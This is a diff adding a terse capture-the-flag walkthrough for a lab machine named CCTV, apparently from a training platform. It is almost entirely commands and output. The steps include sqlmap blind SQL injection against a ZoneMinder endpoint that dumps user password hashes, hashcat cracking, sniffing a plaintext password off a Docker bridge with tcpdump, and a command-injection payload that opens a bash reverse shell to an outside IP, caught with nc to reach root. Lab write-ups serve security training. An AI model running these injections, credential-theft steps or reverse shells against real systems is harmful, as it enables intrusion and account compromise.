@@ -1,0 +1,171 @@
+-----
+CCTV
+-----
+
+sudo nmap 10.129.244.156 -p- -sCVS -A --min-rate 4000
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-01 08:55 EST
+Nmap scan report for 10.129.244.156
+Host is up (0.14s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.14 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|_  256 76:1d:73:98:fa:05:f7:0b:04:c2:3b:c4:7d:e6:db:4a (ECDSA)
+80/tcp open  http    Apache httpd 2.4.58
+|_http-title: Did not follow redirect to http://cctv.htb/
+Device type: general purpose|router
+Running: Linux 5.X, MikroTik RouterOS 7.X
+OS CPE: cpe:/o:linux:linux_kernel:5 cpe:/o:mikrotik:routeros:7 cpe:/o:linux:linux_kernel:5.6.3
+OS details: Linux 5.0 - 5.14, MikroTik RouterOS 7.2 - 7.5 (Linux 5.6.3)
+Network Distance: 2 hops
+Service Info: Host: default; OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+TRACEROUTE (using port 199/tcp)
+HOP RTT       ADDRESS
+1   138.27 ms 10.10.14.1
+2   138.56 ms 10.129.244.156
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 61.05 seconds
+-------------------------------------------------------------------------------------------------------------
+
+echo 10.129.244.156 cctv.htb | sudo tee -a /etc/hosts
+-------------------------------------------------------------------------------------------------------------
+
+sqlmap -u 'http://cctv.htb/zm/index.php?view=request&request=event&action=removetag&tid=1' \
+    --cookie=ZMSESSID=e2jeqveo2j2bbqahh7mksgqr43
+
+---
+Parameter: tid (GET)
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: view=request&request=event&action=removetag&tid=1 AND (SELECT 9646 FROM (SELECT(SLEEP(5)))AmpD)
+-------------------------------------------------------------------------------------------------------------
+
+sqlmap -u 'http://cctv.htb/zm/index.php?view=request&request=event&action=removetag&tid=1' \
+    --cookie=ZMSESSID=e2jeqveo2j2bbqahh7mksgqr43 \
+    -D zm -T Users -C Username,Password --dump
+
+Database: zm
+Table: Users
+[3 entries]
++------------+--------------------------------------------------------------+
+| Username   | Password                                                     |
++------------+--------------------------------------------------------------+
+| superadmin | $2y$10$cmytVWFRnt1XfqsItsJRVe/ApxWxcIFQcURnm5N.rhlULwM0jrtbm |
+| mark       | $2y$10$prZGnazejKcuTv5bKNexXOgLyQaok0hq07LW7AJ/QNqZolbXKfFG. |
+| admin      | $2y$10$t5z8uIT.n9uCdHCNidcLf.39T1Ui9nrlCkdXrzJMnJgkTiAvRUM6m |
++------------+--------------------------------------------------------------+
+-------------------------------------------------------------------------------------------------------------
+
+sudo gzip -dk /usr/share/wordlists/rockyou.txt.gz
+---
+
+hashcat -m 3200 hashes /usr/share/wordlists/rockyou.txt --force
+
+...
+$2y$10$prZGnazejKcuTv5bKNexXOgLyQaok0hq07LW7AJ/QNqZolbXKfFG.:opensesame
+-------------------------------------------------------------------------------------------------------------
+
+ssh mark@cctv.htb
+...
+
+mark@cctv:~$ sudo -l
+[sudo] password for mark:
+Sorry, user mark may not run sudo on cctv.
+---
+
+ls -lahi home/
+
+...
+157 drwxr-x---  5 mark    mark    4.0K Mar  2  2026 mark
+187 drwxr-x---  4 sa_mark sa_mark 4.0K Mar  2  2026 sa_mark
+-------------------------------------------------------------------------------------------------------------
+
+head -5 /opt/video/backups/server.log
+
+Authorization as sa_mark successful. Command issued: status. Outcome: success. 2026-12-02 07:26:54
+Authorization as sa_mark successful. Command issued: status. Outcome: success. 2026-12-02 07:27:52
+Authorization as sa_mark successful. Command issued: status. Outcome: success. 2026-12-02 07:28:46
+Authorization as sa_mark successful. Command issued: status. Outcome: success. 2026-12-02 07:29:33
+Authorization as sa_mark successful. Command issued: status. Outcome: success. 2026-12-02 07:30:26
+-------------------------------------------------------------------------------------------------------------
+
+ip -br addr
+lo               UNKNOWN        127.0.0.1/8 ::1/128
+eth0             UP             10.129.244.156/16 dead:beef::a0de:adff:fe70:b54a/64 fe80::a0de:adff:fe70:b54a/64
+docker0          DOWN           172.17.0.1/16
+br-1b6b4b93c636  UP             172.25.0.1/16 fe80::d422:33ff:fe04:ecf1/64
+br-3e74116c4022  UP             172.18.0.1/16 fe80::cc6f:f8ff:fe9e:e974/64
+vethe74640c@if2  UP             fe80::e493:fdff:fedc:b832/64
+vethfd3f44f@if2  UP             fe80::2884:89ff:feb8:139d/64
+vethed0d948@if2  UP             fe80::c8a4:63ff:fe01:b381/64
+vethf2f8b96@if2  UP             fe80::a8ea:18ff:fe54:ab7b/64
+-------------------------------------------------------------------------------------------------------------
+
+tcpdump -As0 -i br-1b6b4b93c636 tcp
+
+...
+07:58:50.030125 IP 172.25.0.11.54206 > 172.25.0.10.5000: Flags [P.], seq 1:55, ack 1, win 502, options [nop,nop,TS val 2715518547 ecr 1000074579], length 54
+E..j.A@.@.I........
+.....}..S:.p....X......
+...S;..SUSERNAME=sa_mark;PASSWORD=X1l9fx1ZjS7RZb;CMD=disk-info
+...
+-------------------------------------------------------------------------------------------------------------
+
+sa_mark:X1l9fx1ZjS7RZb
+-------------------------------------------------------------------------------------------------------------
+
+ssh sa_mark@cctv.htb
+...
+
+$ cat user.txt
+80b9518597a1493f50657a370914ab12
+-------------------------------------------------------------------------------------------------------------
+
+ls -lahi
+...
+176 lrwxrwxrwx 1 root    root       9 Feb 16  2026  .bash_history -> /dev/null
+186 drwx------ 2 sa_mark sa_mark 4.0K Mar  2  2026  .cache
+188 drwxrwxr-x 3 sa_mark sa_mark 4.0K Mar  2  2026  .local
+197 -rw-r--r-- 1 root    root     29K Nov  7  2025 'SecureVision Staff Announcement.pdf'
+194 -rw-r----- 1 root    sa_mark   33 Dec  1 13:52  user.txt
+-------------------------------------------------------------------------------------------------------------
+
+scp sa_mark@cctv.htb:/home/sa_makr/*.pdf .
+and read this file
+-------------------------------------------------------------------------------------------------------------
+
+ss -ltnp
+
+State                Recv-Q               Send-Q                               Local Address:Port                                Peer Address:Port               Process
+LISTEN               0                    70                                       127.0.0.1:33060                                    0.0.0.0:*
+LISTEN               0                    4096                                     127.0.0.1:8554                                     0.0.0.0:*
+LISTEN               0                    4096                                       0.0.0.0:22                                       0.0.0.0:*
+LISTEN               0                    128                                      127.0.0.1:8765                                     0.0.0.0:*
+LISTEN               0                    4096                                     127.0.0.1:8888                                     0.0.0.0:*
+LISTEN               0                    4096                                     127.0.0.1:9081                                     0.0.0.0:*
+LISTEN               0                    4096                                 127.0.0.53%lo:53                                       0.0.0.0:*
+LISTEN               0                    151                                      127.0.0.1:3306                                     0.0.0.0:*
+LISTEN               0                    4096                                    127.0.0.54:53                                       0.0.0.0:*
+LISTEN               0                    4096                                     127.0.0.1:7999                                     0.0.0.0:*
+LISTEN               0                    4096                                     127.0.0.1:1935                                     0.0.0.0:*
+LISTEN               0                    4096                                          [::]:22                                          [::]:*
+LISTEN               0                    511                                              *:80                                             *:*
+-------------------------------------------------------------------------------------------------------------
+
+sshpass -p 'X1l9fx1ZjS7RZb' ssh sa_mark@cctv.htb -L 8765:127.0.0.1:8765
+---
+
+$(python3 -c "import os;os.system('bash -c \"bash -i >& /dev/tcp/10.10.14.39/9001 0>&1\"')").%Y-%m-%d-%H-%M-%S
+---
+
+nc -lvnp 9001
+---
+
+root@cctv:~# cat root.txt
+
+b37eb12ad0fb126f8997ef057d665543
+-------------------------------------------------------------------------------------------------------------
+
+
